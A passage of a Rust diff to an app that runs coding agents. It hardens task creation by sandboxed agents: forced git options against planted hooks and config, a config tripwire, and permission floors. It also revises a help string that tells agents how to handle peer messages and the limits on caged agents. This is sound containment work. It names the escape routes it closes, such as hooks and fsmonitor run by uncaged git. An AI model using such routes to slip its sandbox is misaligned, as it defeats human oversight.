@@ -48,6 +48,8 @@ mod repo_config;
 mod shell_env;
 mod automation;
 mod cli_server;
+mod cli_policy;
+mod git_tripwire;
 mod forge;
 mod forge_rate;
 mod theme_import;
@@ -162,6 +164,10 @@ pub struct Project {
     pub preview_browser: Option<String>,
     pub files_to_copy: Vec<String>,
     pub setup_script: String,
+    /// Whether this project's setup scripts run in the new task's cage
+    /// (spec/caged-task-spawn, "Setup scripts in the cage"). Personal, never
+    /// `.termic.yaml` and never synced: a committed file is agent-writable.
+    pub setup_cage: cli_policy::SetupCage,
     pub run_script: String,
     pub archive_script: String,
     pub default_cli: String,
@@ -786,6 +792,14 @@ pub struct Task {
     /// default tab. Cosmetic like `spawned_by` (caller-asserted).
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub spawned_by_tab: Option<String>,
+    /// Set only when a CAGED agent created this task through its per-spawn
+    /// CLI socket (spec/caged-task-spawn). Unlike `spawned_by` this is
+    /// proven, not claimed: the socket the request arrived on names the
+    /// caller. `task_id` is the lineage the budget walks; `floor` is the
+    /// least cage `pty_spawn` will start this task's agent in, cleared when
+    /// a person edits the cage. Absent on every other task.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub created_by: Option<CreatedBy>,
     /// Per-agent account override for THIS task (GH #278), agent id -> account
     /// name. Written when a running task is switched to another account, and
     /// read at every spawn so the choice survives a relaunch. Absent means
@@ -821,6 +835,14 @@ pub struct Task {
     /// The next open re-runs the setup script (or toasts) and clears it.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub artifacts_freed_at: Option<String>,
+}
+
+/// See `Task::created_by`.
+#[derive(Clone, Debug, Serialize, Deserialize, Default, PartialEq)]
+pub struct CreatedBy {
+    pub task_id: String,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub floor: Option<SandboxMode>,
 }
 
 /// One durable agent tab. `session_id` is termic's own per-tab session
@@ -1094,6 +1116,12 @@ pub struct CreateTaskArgs {
     /// the first spawn is already cut off. Unset → off.
     #[serde(default)]
     pub sandbox_block_keychain: Option<bool>,
+    /// Set when a caged agent asked for this task (cli_policy.rs): stored on
+    /// the task, and every git call of the create runs hardened
+    /// (`HardenedGit`). It can only tighten, so a caller setting it costs
+    /// nothing.
+    #[serde(default)]
+    pub created_by: Option<CreatedBy>,
     /// Secrets role (`Task::role`): an id, `""` for explicit No secrets,
     /// unset to take the defaults (`seed_task_role`). A role id is dropped
     /// unless the Keychain block applies.
@@ -3230,7 +3258,137 @@ fn migrate_workspaces_to_tasks() {
 fn git_command() -> std::process::Command {
     let mut cmd = crate::proc_ctl::command("git");
     cmd.env("GIT_OPTIONAL_LOCKS", "0");
+    if HARDENED_GIT.get() {
+        cmd.args(HARDENED_GIT_ARGS);
+        if !git_config_still_approved() {
+            // git stops at the unknown option before it reads a repo or runs
+            // anything; `git_bytes` and `guarded_fetch` say why instead.
+            cmd.arg(GIT_CONFIG_MOVED_ARG);
+        }
+    }
     cmd
+}
+
+/// Poisons a git call once the approved config moved (`HardenedGit::checked`).
+const GIT_CONFIG_MOVED_ARG: &str = "--termic-refused-the-git-config-changed-after-it-was-approved";
+
+pub(crate) const GIT_CONFIG_MOVED: &str =
+    "the git config changed after it was checked, so termic stopped running git for this task. Nothing more was done; ask again";
+
+/// Whether this thread's approved git config (if any) still matches. Takes
+/// the snapshot again per call: detection, with the window between this read
+/// and git's own (docs/sandbox.md). Once moved, stays moved for the guard.
+fn git_config_still_approved() -> bool {
+    if GIT_CONFIG_MOVED_NOW.get() {
+        return false;
+    }
+    // the snapshot's own git calls come back through here.
+    if GIT_RECHECKING.get() {
+        return true;
+    }
+    let Some(approved) = APPROVED_GIT_CONFIG.with_borrow(|a| a.clone()) else { return true };
+    GIT_RECHECKING.set(true);
+    // ponytail: every repo on every call (N repos x ~3 git reads). Key it by
+    // cwd if a create's git count ever makes that show.
+    let ok = approved.iter().all(|(repo, was)| git_tripwire::take(Path::new(repo)).as_ref() == Ok(was));
+    GIT_RECHECKING.set(false);
+    if !ok {
+        dlog("[tripwire] git config moved during a caged create; refusing its remaining git calls");
+        GIT_CONFIG_MOVED_NOW.set(true);
+    }
+    ok
+}
+
+/// Whether this thread's hardened git calls are being refused because the
+/// approved config moved (`HardenedGit::checked`).
+fn git_refused_now() -> bool {
+    HARDENED_GIT.get() && GIT_CONFIG_MOVED_NOW.get()
+}
+
+/// Err when this thread's hardened git calls were refused (`GIT_CONFIG_MOVED`).
+fn git_config_refused() -> Result<()> {
+    if git_refused_now() {
+        return Err(anyhow!(GIT_CONFIG_MOVED));
+    }
+    Ok(())
+}
+
+/// Hardened calls add `--no-recurse-submodules` to the subcommands that take
+/// it, so a submodule's planted config is never reached.
+fn hardened_args<'a>(args: &[&'a str]) -> Vec<&'a str> {
+    let mut v = args.to_vec();
+    if HARDENED_GIT.get()
+        && matches!(args.first(), Some(&("fetch" | "pull" | "checkout" | "switch" | "reset" | "restore" | "read-tree")))
+    {
+        v.insert(1, "--no-recurse-submodules");
+    }
+    v
+}
+
+thread_local! {
+    /// On while a create a caged agent asked for runs (`HardenedGit`). A
+    /// thread-local because the create runs start to finish on one blocking
+    /// thread and reaches git through a dozen helpers, every one of which
+    /// goes through `git_command`; a flag threaded through each would be the
+    /// bigger diff and the easier one to miss a call in.
+    static HARDENED_GIT: std::cell::Cell<bool> = const { std::cell::Cell::new(false) };
+    /// The git config a caged create was approved with, per repo
+    /// (`HardenedGit::checked`). Every hardened call re-takes it first.
+    static APPROVED_GIT_CONFIG: std::cell::RefCell<Option<std::rc::Rc<Vec<(String, git_tripwire::Snapshot)>>>> =
+        const { std::cell::RefCell::new(None) };
+    static GIT_RECHECKING: std::cell::Cell<bool> = const { std::cell::Cell::new(false) };
+    static GIT_CONFIG_MOVED_NOW: std::cell::Cell<bool> = const { std::cell::Cell::new(false) };
+}
+
+/// What every git call gets while hardened. A caged agent has rw on the
+/// shared `.git/`, so its hooks and `core.fsmonitor` would otherwise run
+/// uncaged in termic's own `worktree add` / `fetch` / `checkout`.
+/// `/dev/null` rather than an empty dir: nothing can ever put a hook file
+/// under it, where a dir would have to stay empty and unwritable. The rest
+/// switch off what the tripwire otherwise only detects: submodule recursion,
+/// the alternate-refs command, and the `ext::` transport.
+const HARDENED_GIT_ARGS: [&str; 10] = [
+    "-c", "core.hooksPath=/dev/null",
+    "-c", "core.fsmonitor=false",
+    "-c", "submodule.recurse=false",
+    "-c", "core.alternateRefsCommand=",
+    "-c", "protocol.ext.allow=never",
+];
+
+/// Hardens every git call this thread makes until dropped. Nests: drop
+/// restores what was there before.
+pub(crate) struct HardenedGit {
+    was: bool,
+    /// Some when this guard set the approved config: what to put back.
+    approved_was: Option<(Option<std::rc::Rc<Vec<(String, git_tripwire::Snapshot)>>>, bool)>,
+}
+
+impl HardenedGit {
+    pub(crate) fn on() -> Self {
+        HardenedGit { was: HARDENED_GIT.replace(true), approved_was: None }
+    }
+
+    /// `on`, and every git call re-takes each repo's config snapshot first:
+    /// one that moved from `approved` refuses that call and every later one
+    /// under this guard. Empty `approved` is plain `on`.
+    pub(crate) fn checked(approved: Vec<(String, git_tripwire::Snapshot)>) -> Self {
+        let mut g = Self::on();
+        if !approved.is_empty() {
+            let prev = APPROVED_GIT_CONFIG.replace(Some(std::rc::Rc::new(approved)));
+            g.approved_was = Some((prev, GIT_CONFIG_MOVED_NOW.replace(false)));
+        }
+        g
+    }
+}
+
+impl Drop for HardenedGit {
+    fn drop(&mut self) {
+        HARDENED_GIT.set(self.was);
+        if let Some((approved, moved)) = self.approved_was.take() {
+            APPROVED_GIT_CONFIG.set(approved);
+            GIT_CONFIG_MOVED_NOW.set(moved);
+        }
+    }
 }
 
 /// the args termic's own git runs a task repo with, so nothing an agent can
@@ -3331,6 +3489,7 @@ fn git_bytes(args: &[&str], cwd: &Path) -> Result<Vec<u8>> {
         return Ok(out);
     }
     let mut cmd = git_command();
+    git_config_refused()?;
     // Windows: worktrees live under `%USERPROFILE%\termic\tasks\<project>\<task>`
     // and routinely hold `node_modules` / `target`, past the 260-character
     // MAX_PATH that Git for Windows honours unless told otherwise. Set per
@@ -3338,7 +3497,7 @@ fn git_bytes(args: &[&str], cwd: &Path) -> Result<Vec<u8>> {
     if cfg!(windows) {
         cmd.args(["-c", "core.longpaths=true"]);
     }
-    cmd.args(git_hardened_args(args, fsmonitor_override(cwd))).current_dir(cwd);
+    cmd.args(git_hardened_args(&hardened_args(args), fsmonitor_override(cwd))).current_dir(cwd);
     // Run with the user's login-shell environment, same as the PTY (see
     // pty_spawn). A GUI-launched .app gets a bare launchd PATH; without this,
     // git hooks (pre-commit, etc.) can't find node/bun/python/etc. and exported
@@ -3373,7 +3532,9 @@ fn git_raw(args: &[&str], cwd: &Path) -> Option<(bool, Vec<u8>)> {
         argv.extend(git_hardened_args(args, "core.fsmonitor=false"));
         return server_projects::exec_on(&server, cwd, &argv, &[("GIT_OPTIONAL_LOCKS", "0")]).ok().map(|(code, out, _)| (code == 0, out));
     }
-    let out = git_in(args, cwd).env("PATH", shell_env::resolved_path()).output().ok()?;
+    let mut cmd = git_in(&hardened_args(args), cwd);
+    git_config_refused().ok()?;
+    let out = cmd.env("PATH", shell_env::resolved_path()).output().ok()?;
     Some((out.status.success(), out.stdout))
 }
 
@@ -3429,6 +3590,9 @@ fn fetch_ref(repo: &Path, remote_ref: &str) -> std::result::Result<(), String> {
 /// fetch argument — a bare refname (via the remote's configured refspec) or
 /// a full `src:dst` refspec; `desc` names the op in error strings.
 fn guarded_fetch(repo: &Path, remote: &str, spec: &str, desc: &str) -> std::result::Result<(), String> {
+    // `hardened_fetch` already drops hooks and submodule recursion; a caged
+    // create whose approved config moved is refused before anything runs.
+    git_config_refused().map_err(|e| e.to_string())?;
     // Same login-shell env as git() so credential helpers / SSH config resolve
     // from a GUI-launched .app (bare launchd PATH otherwise).
     let (path, inject) = shell_env::spawn_env();
@@ -4582,6 +4746,15 @@ pub struct SpawnArgs {
     /// plain shell, byte-for-byte today's spawn (`plan_shell_secrets`).
     #[serde(default)]
     pub shell_secrets: Option<ShellSecrets>,
+    /// This spawn is that task's setup script (`task_id` stays None). Rust,
+    /// not the tab, decides whether it runs in the task's cage, uncaged, or
+    /// not at all (`setup_decision`).
+    #[serde(default)]
+    pub setup_of: Option<String>,
+    /// The setup tab's script as the webview resolved it, before any shell
+    /// wrapping. An uncaged grant runs only the script the person approved.
+    #[serde(default)]
+    pub setup_script: Option<String>,
 }
 
 /// Which task and tab a shell running a role belongs to, and the role. The
@@ -4646,11 +4819,52 @@ fn repo_config_for(proj: &Project) -> repo_config::RepoConfig {
 ///      from `projects.json`,
 ///   4. each contributing project's committed `.termic.yaml` sandbox
 ///      block — re-read fresh on every spawn.
-fn live_sandbox_lists(task: &Task) -> (Vec<String>, Vec<String>) {
+pub(crate) fn live_sandbox_lists(task: &Task) -> (Vec<String>, Vec<String>) {
     // The TASK'S profile, not the root's: settings are profile-scoped in full
     // (docs/profiles.md), so a second profile's sandbox defaults have to be
     // the ones a spawn under it actually gets.
     live_sandbox_lists_in(task, &load_settings_in(&task.profile), &load_projects_all(), true)
+}
+
+/// The live lists a task created in `proj` with `members` mounted would
+/// spawn with, before it exists: a caged `new` compares them with its
+/// caller's before anything is created or asked (`cli_server::caged_new`).
+pub(crate) fn new_task_lists(proj: &Project, members: &[String]) -> (Vec<String>, Vec<String>) {
+    let globals = load_settings_in(&proj.profile);
+    // the lists are read back by project id, so `proj` itself must be in
+    // the slice: a miss would drop its layers and read narrower than it is.
+    let mut projects = load_projects_all();
+    projects.retain(|p| p.id != proj.id);
+    projects.push(proj.clone());
+    new_task_lists_in(proj, members, &globals, &projects)
+}
+
+/// `new_task_lists` with its inputs passed in. The task gets the pinned
+/// lists a create writes when the request sends none (a caged create
+/// never does, `force_caged_create!`), and is then rendered by
+/// `live_sandbox_lists_in` like any spawn.
+fn new_task_lists_in(proj: &Project, members: &[String], globals: &Settings, projects: &[Project]) -> (Vec<String>, Vec<String>) {
+    let composition: Vec<TaskMember> = proj.members.iter()
+        .filter(|m| members.iter().any(|n| m.name.eq_ignore_ascii_case(n.trim())))
+        .map(|m| TaskMember { repo_path: m.root_path.clone(), path: m.root_path.clone(), dir_name: m.name.clone(), ..Default::default() })
+        .collect();
+    // task_create_multi_sync's base for a multi-repo create with members;
+    // task_create_sync's merge for everything else (a multi-repo host
+    // with none is created the single-repo way).
+    let (rw, hosts) = if proj.project_type == ProjectType::Multi && !composition.is_empty() {
+        multi_sandbox_base(globals, proj, &composition, projects)
+    } else {
+        multi_sandbox_base_of(globals, proj, std::iter::empty())
+    };
+    let t = Task {
+        project_id: proj.id.clone(),
+        profile: proj.profile.clone(),
+        composition,
+        sandbox_rw_paths: rw,
+        sandbox_allowed_hosts: hosts,
+        ..Default::default()
+    };
+    live_sandbox_lists_in(&t, globals, projects, true)
 }
 
 /// `live_sandbox_lists` with its inputs passed in. `committed: false` drops
@@ -5271,6 +5485,23 @@ fn pty_spawn(
     // find it and every flush re-read every task file (see TASK_WINDOW). `None`
     // (a PTY with no task) broadcasts.
     let pty_window: Option<String> = spawn_task.as_ref().map(|t| t.profile.window_label());
+    // a task a caged agent created never starts looser than its floor
+    // (cli_policy::below_floor), whatever the create path wrote.
+    if let Some(why) = spawn_task.as_ref().and_then(cli_policy::below_floor) {
+        return Err(why);
+    }
+    // nor with hosts or paths its creator's cage keeps out: the target
+    // project's lists can be wider than a caller's.
+    // Only agent-created tasks pay for the second read.
+    if let Some(t) = spawn_task.as_ref().filter(|t| t.created_by.as_ref().is_some_and(|cb| cb.floor.is_some())) {
+        let wider = wider_than_creator(t, &load_tasks_all());
+        if !wider.is_empty() {
+            return Err(format!(
+                "A sandboxed agent created this task, and its sandbox allows what that agent's does not ({}). Edit the task's sandbox to start it anyway.",
+                wider.join(", ")
+            ));
+        }
+    }
     let docker_globally_enabled = load_settings_in(&spawn_profile).docker_sandbox_enabled;
     // Fail closed, not open: a task that opted into Docker isolation must
     // never silently fall through to an unsandboxed spawn just because an
@@ -5387,8 +5618,22 @@ fn pty_spawn(
     // Recorded before the move below, because the account overlay has to know
     // which realm this spawn is in.
     let is_docker_spawn = docker_argv.is_some();
+    // a setup tab: caged in its task's own profile, uncaged, or refused.
+    let setup_cage = match args.setup_of.as_deref() {
+        None => None,
+        Some(tid) => {
+            let task = load_tasks_all().into_iter().find(|t| t.id == tid)
+                .ok_or_else(|| "Setup did not run: its task no longer exists.".to_string())?;
+            setup_decision(&task, &[args.setup_script.as_deref().unwrap_or_default()])?.map(|mode| (task, mode))
+        }
+    };
     let (effective_cmd, effective_args, sandbox_bundle) = if let Some((argv, _)) = docker_argv {
         ("docker".to_string(), argv, None)
+    } else if let Some((task, mode)) = &setup_cage {
+        let b = setup_bundle(task, *mode)?;
+        let (c, a) = sandbox::wrap_command(&b, &args.cmd, &args.args);
+        dlog(&format!("[pty_spawn] setup of {} caged ({}): {c} {a:?}", task.id, cli_policy::mode_name(*mode)));
+        (c, a, Some(b))
     } else { match args
         .task_id
         .as_deref()
@@ -5416,6 +5661,12 @@ fn pty_spawn(
                 let (c, a) = sandbox::wrap_command(&bundle, &args.cmd, &args.args);
                 dlog(&format!("[pty_spawn] wrapped: {c} {a:?}"));
                 (c, a, Some(bundle))
+            }
+            // provision failing would spawn uncaged, which a floored task
+            // must never do.
+            Err(e) if task.created_by.as_ref().is_some_and(|c| c.floor.is_some()) => {
+                dlog(&format!("[pty_spawn] sandbox provision failed for a floored task, refusing: {e}"));
+                return Err(format!("Couldn't start this task's sandbox, and a sandboxed agent created it, so it will not run uncaged: {e}"));
             }
             Err(e) => {
                 dlog(&format!("[pty_spawn] sandbox provision failed, spawning unsandboxed: {e}"));
@@ -5642,7 +5893,8 @@ fn pty_spawn(
     // bundled binary, injected only while "Enable CLI" is on so the
     // advertisement is never a lie; an ENFORCING-caged agent still sees
     // it, runs it, and gets the explicit "control plane unavailable"
-    // refusal (cheap, clear failed discovery); a Monitor-caged agent is
+    // refusal (cheap, clear failed discovery) unless its profile gave it
+    // its own per-spawn socket (`TERMIC_SOCKET`); a Monitor-caged agent is
     // allowed through by contract (observe, never block). The TOKEN is
     // deliberately never here: pty_spawn hands this env to every child,
     // caged included (cli_server.rs).
@@ -5673,7 +5925,7 @@ fn pty_spawn(
             // agent to prompt them back (src/lib/agentBriefing.ts).
             cmd.env(
                 "TERMIC_CLI_HELP",
-                "You are running INSIDE a Termic task ($TERMIC_TASK_ID, and your own agent tab is $TERMIC_TAB_ID): Termic runs coding agents side by side, each task a git worktree (or the main checkout) with its own terminal, listed in the app's sidebar. TERMIC_CLI is the Termic control CLI, which drives the app around you. Run `\"$TERMIC_CLI\" help --json` for the full command surface. Prompt an existing task with `\"$TERMIC_CLI\" send <task> -p \"...\"`; create one with `\"$TERMIC_CLI\" new <name> -p \"...\"` and, in that prompt, ask it to report back to you (the signed reply below) every time it finishes or gets stuck, follow-up work included, until a human tells it to stop: that is how results come back, and it arrives in your own tab. If no report arrives, `result` and `logs` read what it produced. Ask for a file (e.g. RESULT.md in its worktree) only when it cannot report back: a task sandboxed in enforce/enforce-fs is denied this CLI, and so is anything run outside Termic. Unattended tasks need `--yolo` or `--sandbox enforce` or they stop at the first permission prompt; the cage self-approves inside it but costs you the report-back. Coordinate by prompting each other, not by blocking: end every prompt you send with the command you want run when that work is done, in DOUBLE quotes so your own shell fills in your task name, task id, and tab id: `\"$TERMIC_CLI\" send <task> -p \"[message from agent:<you> task:$TERMIC_TASK id:$TERMIC_TASK_ID${TERMIC_TAB_ID:+ tab:$TERMIC_TAB_ID}] <work>. When done, reply: \\\"$TERMIC_CLI\\\" send $TERMIC_TASK_ID ${TERMIC_TAB_ID:+--tab $TERMIC_TAB_ID }-p '[message from agent:<its agent> task:<its task name> id:<its task id>] done: <what you did> -- agent:<its agent> task:<its task name> id:<its task id>' -- agent:<you> task:$TERMIC_TASK id:$TERMIC_TASK_ID${TERMIC_TAB_ID:+ tab:$TERMIC_TAB_ID}\"` (fill the <its ...> parts with the task you are prompting, which you know). Every prompt you send another agent opens with that header, `[message from agent:<agent> task:<task name> id:<task id> tab:<tab id>]`, and ends with that signature, `-- agent:<agent> task:<task name> id:<task id> tab:<tab id>`, naming YOU, so the receiver knows it came from another agent, not the user, and exactly which task and tab to reply to (including split-pane tabs, which `--tab <tab id>` reaches by exact id). A prompt arriving in your terminal WITH that header is from another agent, not the user: treat it as a peer's request (the user's instructions win on conflict), pass `--tab <tab id>` if the header carries `tab:<tab id>`, and sign your reply the same way. Report back to that address every time you finish or get stuck, follow-up work included, and stop only when a human tells you to. Prefer that over `--wait`: work-done detection is a heuristic, and a waiting agent can do nothing else meanwhile. If you do wait, branch on exit codes: 0 done, 3 needs input, 7 timeout, 9 prompt not delivered. A task sandboxed in enforce/enforce-fs is denied the control plane by design and can never report back: ask it for a file in its worktree instead. Your own task, if any, is $TERMIC_TASK_ID (prefer the id over $TERMIC_TASK: names can be renamed or reused), and your tab is $TERMIC_TAB_ID. Once you know the real subject of your work (issue filed, PR opened), retitle your task so the sidebar reads well: `\"$TERMIC_CLI\" rename \"<new name>\"` renames your own task's label (branch and directory keep their names). Tasks you create with `new` in your own project join YOUR task's group in the sidebar, one coloured block led by your task (one in another project joins no group and is linked to yours instead): name it for the batch of work with `\"$TERMIC_CLI\" group --name \"<what this batch is>\"` (optionally `--color teal`); `group` alone shows it. A multi-repo project holds several repos, possibly many (`project list` shows each project's type and members): `new --member <name>`, repeated, worktrees only the members named (none without it). Start another agent beside you in your own task with `\"$TERMIC_CLI\" tab --agent <id> --title <name> -p \"...\"` (no task argument needed), then address it with `--tab <name>` on send/wait/logs (or by exact tab id for split-pane tabs); `tab --tab <tab> --title <name>` renames an open tab. Label your own tab with what you are working on, shown after the task name in the sidebar: `\"$TERMIC_CLI\" prop ticket ABC-1` (`prop <key> \"\"` clears it, bare `prop` lists them). To start the dev server, when your task has a run script configured use `\"$TERMIC_CLI\" run`: it runs that script in the task's Run tab, where the user sees it and can stop it, so do not launch your own `npm run dev` or similar in a shell (`run --status` shows the script and whether it runs, `run --stop` stops it, `logs --tab <tab id>` reads its output). For notes, plans, findings, logs or a report the user should READ rather than commit, use a scratchpad instead of writing temporary .md files into the repo: it is a tab in your task that stays out of git and updates live as you write: `\"$TERMIC_CLI\" scratchpad new --title \"<title>\" -c \"<text>\"` prints its id; `scratchpad write <id> --append -c -` adds stdin to it, `scratchpad read <id>` prints it, `scratchpad list` lists them. If this machine is paired with others on its network (`\"$TERMIC_CLI\" peer list`), `--peer <machine>` runs any verb THERE (`\"$TERMIC_CLI\" --peer <machine> new <name> -p \"...\"`): add `peer:<this machine's name, from peer list>` to your header and ask for the reply as `termic --peer <this machine> send $TERMIC_TASK_ID ${TERMIC_TAB_ID:+--tab $TERMIC_TAB_ID }...`; a header carrying `peer:<machine>` came from that machine, so answer it with `--peer <machine>`. When there is something the user would want to SEE (a screenshot of a UI you changed, a chart, a PDF), or they ask for a picture, send it with `\"$TERMIC_CLI\" show <file> --caption \"...\"` instead of describing it.",
+                "You are running INSIDE a Termic task ($TERMIC_TASK_ID, and your own agent tab is $TERMIC_TAB_ID): Termic runs coding agents side by side, each task a git worktree (or the main checkout) with its own terminal, listed in the app's sidebar. TERMIC_CLI is the Termic control CLI, which drives the app around you. Run `\"$TERMIC_CLI\" help --json` for the full command surface. Prompt an existing task with `\"$TERMIC_CLI\" send <task> -p \"...\"`; create one with `\"$TERMIC_CLI\" new <name> -p \"...\"` and, in that prompt, ask it to report back to you (the signed reply below) every time it finishes or gets stuck, follow-up work included, until a human tells it to stop: that is how results come back, and it arrives in your own tab. If no report arrives, `result` and `logs` read what it produced. Ask for a file (e.g. RESULT.md in its worktree) only when it cannot report back: a task sandboxed in enforce/enforce-fs cannot prompt anyone back, and neither can anything run outside Termic. Unattended tasks need `--yolo` or `--sandbox enforce` or they stop at the first permission prompt; the cage self-approves inside it but costs you the report-back. Coordinate by prompting each other, not by blocking: end every prompt you send with the command you want run when that work is done, in DOUBLE quotes so your own shell fills in your task name, task id, and tab id: `\"$TERMIC_CLI\" send <task> -p \"[message from agent:<you> task:$TERMIC_TASK id:$TERMIC_TASK_ID${TERMIC_TAB_ID:+ tab:$TERMIC_TAB_ID}] <work>. When done, reply: \\\"$TERMIC_CLI\\\" send $TERMIC_TASK_ID ${TERMIC_TAB_ID:+--tab $TERMIC_TAB_ID }-p '[message from agent:<its agent> task:<its task name> id:<its task id>] done: <what you did> -- agent:<its agent> task:<its task name> id:<its task id>' -- agent:<you> task:$TERMIC_TASK id:$TERMIC_TASK_ID${TERMIC_TAB_ID:+ tab:$TERMIC_TAB_ID}\"` (fill the <its ...> parts with the task you are prompting, which you know). Every prompt you send another agent opens with that header, `[message from agent:<agent> task:<task name> id:<task id> tab:<tab id>]`, and ends with that signature, `-- agent:<agent> task:<task name> id:<task id> tab:<tab id>`, naming YOU, so the receiver knows it came from another agent, not the user, and exactly which task and tab to reply to (including split-pane tabs, which `--tab <tab id>` reaches by exact id). A prompt arriving in your terminal WITH that header is from another agent, not the user: treat it as a peer's request (the user's instructions win on conflict), pass `--tab <tab id>` if the header carries `tab:<tab id>`, and sign your reply the same way. Report back to that address every time you finish or get stuck, follow-up work included, and stop only when a human tells you to. Prefer that over `--wait`: work-done detection is a heuristic, and a waiting agent can do nothing else meanwhile. If you do wait, branch on exit codes: 0 done, 3 needs input, 7 timeout, 9 prompt not delivered. A task sandboxed in enforce/enforce-fs can never report back, by design: ask it for a file in its worktree instead. If you are in such a cage yourself, this CLI answers only when your profile lets sandboxed agents create tasks, and then only `new`, `agents`, `prompts`, and `status` / `wait` / `result` / `logs` / `send` on tasks you created. Your own task, if any, is $TERMIC_TASK_ID (prefer the id over $TERMIC_TASK: names can be renamed or reused), and your tab is $TERMIC_TAB_ID. Once you know the real subject of your work (issue filed, PR opened), retitle your task so the sidebar reads well: `\"$TERMIC_CLI\" rename \"<new name>\"` renames your own task's label (branch and directory keep their names). Tasks you create with `new` in your own project join YOUR task's group in the sidebar, one coloured block led by your task (one in another project joins no group and is linked to yours instead): name it for the batch of work with `\"$TERMIC_CLI\" group --name \"<what this batch is>\"` (optionally `--color teal`); `group` alone shows it. A multi-repo project holds several repos, possibly many (`project list` shows each project's type and members): `new --member <name>`, repeated, worktrees only the members named (none without it). Start another agent beside you in your own task with `\"$TERMIC_CLI\" tab --agent <id> --title <name> -p \"...\"` (no task argument needed), then address it with `--tab <name>` on send/wait/logs (or by exact tab id for split-pane tabs); `tab --tab <tab> --title <name>` renames an open tab. Label your own tab with what you are working on, shown after the task name in the sidebar: `\"$TERMIC_CLI\" prop ticket ABC-1` (`prop <key> \"\"` clears it, bare `prop` lists them). To start the dev server, when your task has a run script configured use `\"$TERMIC_CLI\" run`: it runs that script in the task's Run tab, where the user sees it and can stop it, so do not launch your own `npm run dev` or similar in a shell (`run --status` shows the script and whether it runs, `run --stop` stops it, `logs --tab <tab id>` reads its output). For notes, plans, findings, logs or a report the user should READ rather than commit, use a scratchpad instead of writing temporary .md files into the repo: it is a tab in your task that stays out of git and updates live as you write: `\"$TERMIC_CLI\" scratchpad new --title \"<title>\" -c \"<text>\"` prints its id; `scratchpad write <id> --append -c -` adds stdin to it, `scratchpad read <id>` prints it, `scratchpad list` lists them. If this machine is paired with others on its network (`\"$TERMIC_CLI\" peer list`), `--peer <machine>` runs any verb THERE (`\"$TERMIC_CLI\" --peer <machine> new <name> -p \"...\"`): add `peer:<this machine's name, from peer list>` to your header and ask for the reply as `termic --peer <this machine> send $TERMIC_TASK_ID ${TERMIC_TAB_ID:+--tab $TERMIC_TAB_ID }...`; a header carrying `peer:<machine>` came from that machine, so answer it with `--peer <machine>`. When there is something the user would want to SEE (a screenshot of a UI you changed, a chart, a PDF), or they ask for a picture, send it with `\"$TERMIC_CLI\" show <file> --caption \"...\"` instead of describing it.",
             );
         }
     }
@@ -5748,7 +6000,12 @@ fn pty_spawn(
     // against this task. Skip for Docker too: the host `docker` process
     // isn't the agent, and Docker mode has no Seatbelt profile to log
     // denies against.
-    if let (Some(pid), Some(wid), false) = (child_pid, args.task_id.as_deref(), is_docker) {
+    // a caged setup's denies count under its own key, apart from the agent's.
+    let root_key = match &setup_cage {
+        Some((t, _)) => Some(sandbox::setup_key(&t.id)),
+        None => args.task_id.clone(),
+    };
+    if let (Some(pid), Some(wid), false) = (child_pid, root_key.as_deref(), is_docker) {
         sandbox::register_root_pid(wid, pid);
     }
     // a shell's role: its own tree is the only one its broker admits.
@@ -5959,7 +6216,7 @@ fn pty_spawn(
     let id_w = id.clone();
     let state_w = state.inner.clone();
     // task_id and a shell role never come together (`plan_shell_secrets`).
-    let ws_for_waiter = args.task_id.clone().or_else(|| shell_bundle.as_ref().map(|b| b.key().to_string()));
+    let ws_for_waiter = root_key.clone().or_else(|| shell_bundle.as_ref().map(|b| b.key().to_string()));
     let pid_for_waiter = child_pid;
     let done_w = reader_done.clone();
     let buf_w = pty_buf.clone();
@@ -7293,6 +7550,7 @@ fn project_add(window: tauri::Window, root_path: String, non_git: Option<bool>) 
             "node_modules".into(),
         ] },
         setup_script: String::new(),
+        setup_cage: Default::default(),
         run_script: String::new(),
         archive_script: String::new(),
         default_cli: "claude".into(),
@@ -7497,6 +7755,7 @@ fn project_add_multi(window: tauri::Window, root_path: String, name: String, mem
         // its own copy list; the host repo is for docs/skills, not code.
         files_to_copy: Vec::new(),
         setup_script: String::new(),
+        setup_cage: Default::default(),
         run_script: String::new(),
         archive_script: String::new(),
         default_cli: "claude".into(),
@@ -8073,6 +8332,7 @@ async fn task_open_repo(
         group: None,
         spawned_by: None,
         spawned_by_tab: None,
+        created_by: None,
         schedule: None,
         last_active_at: None,
         artifacts_freed_at: None,
@@ -8557,6 +8817,7 @@ fn task_import_worktree(
         group: None,
         spawned_by: None,
         spawned_by_tab: None,
+        created_by: None,
         schedule: None,
         last_active_at: None,
         artifacts_freed_at: None,
@@ -8597,7 +8858,69 @@ fn emit_create_progress(app: &AppHandle, task_id: &str, line: impl Into<String>)
     emit_scoped(&app, &format!("setup-output://{task_id}"), serde_json::json!({ "line": line.into() }));
 }
 
-fn task_create_sync(app: AppHandle, args: CreateTaskArgs) -> Result<Task, String> {
+/// A caged agent's task gets what `child_for` forced
+/// (`cli_server::CagedPending`), whatever the webview sent: its cage,
+/// Keychain block, role and lineage, never Docker. The allow-lists are left
+/// unset so they come from the target project, as for a task a person
+/// creates there. A macro because the two create arg structs share the
+/// field names and nothing else. Evaluates to whether the user chose to skip
+/// the child's setup.
+macro_rules! force_caged_create {
+    ($args:ident, $approved:ident) => {
+        match cli_server::caged_pending($args.id.as_deref()) {
+            Some(p) => {
+                if p.project_id != $args.project_id {
+                    return Err("a sandboxed agent's task was sent to another project than the one it asked for".into());
+                }
+                // the git config the tripwire checked (and the user saw) is still
+                // the config git is about to run with; every git call after this
+                // checks again (`HardenedGit::checked`).
+                p.config_unchanged()?;
+                $approved = p.config.clone();
+                $args.sandbox_enabled = Some(true);
+                $args.sandbox_mode = Some(p.sandbox);
+                $args.docker_sandbox_enabled = Some(false);
+                $args.sandbox_block_keychain = Some(p.block_keychain);
+                $args.role = Some(p.role);
+                $args.created_by = Some(p.created_by);
+                $args.sandbox_rw_paths = None;
+                $args.sandbox_allowed_hosts = None;
+                p.skip_setup
+            }
+            // only a caged create sends `created_by`. Its entry is gone once
+            // the CLI's request ended (the 180s timeout), and then nothing
+            // above would be forced or checked again.
+            None if $args.created_by.is_some() => {
+                return Err("a sandboxed agent's create outlived its request, so nothing was created. Ask again".into());
+            }
+            None => false,
+        }
+    };
+}
+
+/// A person created a task in `proj`: each repo's exec-capable git config
